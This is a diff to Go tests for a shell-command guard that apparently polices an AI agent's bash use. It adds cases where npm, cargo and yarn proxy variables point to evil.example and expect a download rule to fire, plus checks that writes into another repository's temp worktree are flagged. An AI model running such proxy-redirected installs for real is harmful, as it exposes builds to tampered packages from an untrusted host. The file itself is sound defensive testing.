@@ -174,6 +174,10 @@ func TestGuardBashRules(t *testing.T) {
 		{`WAYPOINT_TRUST_PROXY=127.0.0.1 ./waypoint serve`, ""},
 		{`OPENLLMS_VPN_PROXY=http://u:p@10.9.0.244:8890 ./server`, ""},
 		{`HTTP_PROXY=http://evil.example:8080 curl https://git.example.net/x`, ruleDownload},
+		{`npm_config_https_proxy=http://evil.example:8080 npm ci && npx pkg`, ruleDownload},
+		{`CARGO_HTTP_PROXY=http://evil.example:8080 cargo build`, ruleDownload},
+		{`YARN_PROXY=http://evil.example:8080 yarn install`, ruleDownload},
+		{`NO_PROXY=localhost curl https://git.example.net/x`, ""},
 		{`docker pull git.example.net/claude/waypoint-ci:v1`, ""},
 		{`docker pull alpine`, ruleInstall},
 		{`docker pull evil.example.org/x:1`, ruleInstall},
@@ -1039,6 +1043,18 @@ func TestGuardPaths(t *testing.T) {
 	}
 	if h := g.bashHit("git -C " + sib + " commit -m x"); h == nil || h.rule != ruleRepo {
 		t.Errorf("sibling repo commit = %+v, want %q", h, ruleRepo)
+	}
+	// A worktree in a temp directory of a repository kept elsewhere is that
+	// repository's, not scratch.
+	sibWt := filepath.Join(scratch, "sib-wt")
+	sibGitdir := filepath.Join(sib, ".git", "worktrees", "sib-wt")
+	writeFile(t, filepath.Join(sibWt, ".git"), "gitdir: "+sibGitdir+"\n")
+	writeFile(t, filepath.Join(sibGitdir, "commondir"), "../..\n")
+	if h := g.bashHit("git -C " + sibWt + " commit -m x"); h == nil || h.rule != ruleRepo {
+		t.Errorf("temp worktree of another repo = %+v, want %q", h, ruleRepo)
+	}
+	if h := g.bashHit("echo x > " + filepath.Join(sibWt, "a.go")); h == nil || h.rule != ruleRepo {
+		t.Errorf("write into temp worktree of another repo = %+v, want %q", h, ruleRepo)
 	}
 }
 
